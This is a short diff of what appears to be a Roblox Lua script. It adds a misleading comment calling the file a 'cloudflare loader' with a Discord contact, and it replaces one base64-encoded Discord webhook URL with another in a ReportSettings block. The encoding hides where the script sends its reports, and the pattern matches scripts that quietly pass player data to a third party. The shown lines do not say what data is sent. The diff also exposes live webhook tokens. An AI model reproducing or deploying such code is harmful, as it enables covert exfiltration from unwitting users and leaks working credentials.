@@ -1,3 +1,4 @@
+--this is a cloudflare loader, if you need access to the code my dc: kamuworl
 if not game:IsLoaded() then game.Loaded:Wait() end
 
 local Players = game:GetService("Players")
@@ -99,7 +100,7 @@ if math.random() < 0.15 then
 end
 
 ReportSettings = {
-    Webhook = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MTIzODA0MzI5MjIxMzMzOS9NN3h0bTV5YTh1a3lFZi1wQ2JPdUx1cl9EUDN3dnp2WnF1RjdqX0JKUGNzZUNValN4am1tVExhcUpUX283SE5INmF2RA==";
+    Webhook = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MTIyNjk2NTQ2ODMxNTY3OC9uMlpwMnpYZ0VYeGZVejY5X0NLdzdZc0FycmZGbTk0UXpyUDlSN2RIQ2tyUldMM3drU3I4X0pFcWdCY1owT1J2RFk1Zw==";
 }
 
 local function b64decode(data)
